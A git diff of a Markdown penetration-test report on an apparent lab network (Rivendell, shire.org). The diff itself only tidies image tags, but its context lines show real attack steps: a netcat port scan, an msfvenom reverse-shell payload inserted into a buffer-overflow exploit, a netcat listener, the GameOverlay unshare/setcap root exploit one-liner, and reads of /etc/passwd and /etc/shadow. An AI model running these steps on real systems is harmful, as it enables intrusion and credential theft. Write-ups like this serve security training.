@@ -84,7 +84,7 @@ Based on the findings of this vulnerability assessment, the following recommenda
 The enumeration phase began by establishing access to the Rivendell network through the compromised gateway fw-rivendell.shire.org using credentials obtained from previous assessments (_Figure 1.1_).
 
 <div align="center">
-<img width="697" height="518" alt="image" src="https://github.com/user-attachments/assets/f6cd012d-5585-457c-92e0-f5e59b86939b" />
+<img src="https://github.com/user-attachments/assets/f6cd012d-5585-457c-92e0-f5e59b86939b" />
 <br>
 <b>Figure 1.1: SSH connection to fw-rivendell gateway</b> 
 </div><br>
@@ -96,7 +96,7 @@ nc -zv 10.0.6.52 1-65535 2>&1 | grep succeeded
 ```
 
 <div align="center">
-<img width="674" height="78" alt="image" src="https://github.com/user-attachments/assets/ee1589de-9f5c-46af-acff-09b6588d944d" />
+<img src="https://github.com/user-attachments/assets/ee1589de-9f5c-46af-acff-09b6588d944d" />
 <br>
 <b>Figure 1.2: Netcat port scan revealing open ports</b>
 </div><br>
@@ -111,7 +111,7 @@ nmap -Pn 10.0.6.52 -p 7070
 ```
 
 <div align="center">
-<img width="620" height="208" alt="image" src="https://github.com/user-attachments/assets/db0edbf5-dbc8-4532-8139-e3a97e40525b" />
+<img src="https://github.com/user-attachments/assets/db0edbf5-dbc8-4532-8139-e3a97e40525b" />
 <br>
 <b>Figure 1.3: `nmap` scan results showing RealServer on port 7070</b>
 </div><br>
@@ -126,7 +126,7 @@ openssl s_client -connect 127.0.0.1:9111
 ```
 
 <div align="center">
-<img width="741" height="347" alt="image" src="https://github.com/user-attachments/assets/1e7e689c-e498-4170-ae3a-07a21d3e3f98" />
+<img src="https://github.com/user-attachments/assets/2984690b-6bac-4d12-9a58-995b38734f50" />
 <br>
 <b>Figure 2.1: OpenSSL connection revealing AnyDesk Client certificate</b>
 </div><br>
@@ -181,7 +181,7 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.6.50 LPORT=4449 -b "\x00\x25\
 ```
 
 <div align="center">
-<img width="900" height="374" alt="{7214453C-844F-4D23-98E8-BB90D611BE32}" src="https://github.com/user-attachments/assets/2d39e2eb-9f9b-45c9-85f4-3dc41c30045a" />
+<img alt="{7214453C-844F-4D23-98E8-BB90D611BE32}" src="https://github.com/user-attachments/assets/2d39e2eb-9f9b-45c9-85f4-3dc41c30045a" />
 <br>
 <b>Figure 3.2: Msfvenom payload generation</b>
 </div><br>
@@ -189,7 +189,7 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.0.6.50 LPORT=4449 -b "\x00\x25\
 The generated shellcode was inserted into the exploit script, replacing the existing shellcode variable (_Figure 3.3_).
 
 <div align="center">
-<img width="932" height="498" alt="{E8288DB5-F95F-43C3-888D-551B33A4FEE9}" src="https://github.com/user-attachments/assets/03f7e434-567c-438f-9c97-29b7270cfa84" />
+<img alt="{E8288DB5-F95F-43C3-888D-551B33A4FEE9}" src="https://github.com/user-attachments/assets/03f7e434-567c-438f-9c97-29b7270cfa84" />
 <br>
 <b>Figure 3.3: Updated exploit script with new shellcode</b>
 </div><br>
@@ -203,7 +203,7 @@ nc -nlvp 4449
 ```
 
 <div align="center">
-<img width="291" height="33" alt="{1A8AA670-9B2D-4021-B06E-6141859F8884}" src="https://github.com/user-attachments/assets/2514f842-ada5-4ea6-a335-c8b9a33c855b" />
+<img alt="{1A8AA670-9B2D-4021-B06E-6141859F8884}" src="https://github.com/user-attachments/assets/2514f842-ada5-4ea6-a335-c8b9a33c855b" />
 <br>
 <b>Figure 3.4: Netcat listener waiting for connection</b>
 </div><br>
@@ -217,7 +217,7 @@ python3 exploit.py
 ```
 
 <div align="center">
-<img width="943" height="133" alt="{982A666E-FAC5-4DC7-AB47-EC27B6680BDC}" src="https://github.com/user-attachments/assets/011f5489-fc9a-48fc-895e-8af257ddbb0b" />
+<img alt="{982A666E-FAC5-4DC7-AB47-EC27B6680BDC}" src="https://github.com/user-attachments/assets/011f5489-fc9a-48fc-895e-8af257ddbb0b" />
 <br>
 <b>Figure 3.5: Exploit execution sending payload to target</b>
 </div><br>
@@ -225,7 +225,7 @@ python3 exploit.py
 The exploit successfully triggered the buffer overflow, establishing a reverse shell connection to the Rivendell gateway as the `theoden` user (_Figure 3.6_).
 
 <div align="center">
-<img width="426" height="83" alt="{AD1D066E-115A-4D9D-A114-F6E49ACAE452}" src="https://github.com/user-attachments/assets/0d6cdbaa-6794-4621-8cd0-9469c045f99a" />
+<img alt="{AD1D066E-115A-4D9D-A114-F6E49ACAE452}" src="https://github.com/user-attachments/assets/0d6cdbaa-6794-4621-8cd0-9469c045f99a" />
 <br>
 <b>Figure 3.6: Successful reverse shell as theoden user</b>
 </div><br>
@@ -250,7 +250,7 @@ unshare -rm sh -c "mkdir l u w m && cp /u*/b*/p*3 l/;setcap cap_setuid+eip l/pyt
 ```
 
 <div align="center">
-<img width="1184" height="141" alt="image" src="https://github.com/user-attachments/assets/c3c0286e-cd27-4874-8d62-72010811a9e6" />
+<img alt="image" src="https://github.com/user-attachments/assets/c3c0286e-cd27-4874-8d62-72010811a9e6" />
 <br>
 <b>Figure 4.2: GameOverlay exploit execution resulting in root shell</b>
 </div><br>
@@ -268,7 +268,7 @@ pwd
 ```
 
 <div align="center">
-<img width="533" height="149" alt="image" src="https://github.com/user-attachments/assets/50761c12-34ea-41ba-b31c-d1ee4c0dffbe" />
+<img alt="image" src="https://github.com/user-attachments/assets/50761c12-34ea-41ba-b31c-d1ee4c0dffbe" />
 
 <br>
 <b>Figure 5.1: Root access verification</b>
@@ -284,7 +284,7 @@ cat /etc/passwd
 ```
 
 <div align="center">
-<img width="1176" height="200" alt="image" src="https://github.com/user-attachments/assets/20cbb343-7160-432c-b237-e433d804df64" />
+<img alt="image" src="https://github.com/user-attachments/assets/20cbb343-7160-432c-b237-e433d804df64" />
 <br>
 <b>Figure 5.2: Password hash extraction from /etc/shadow and /etc/passwd</b>
 </div><br>
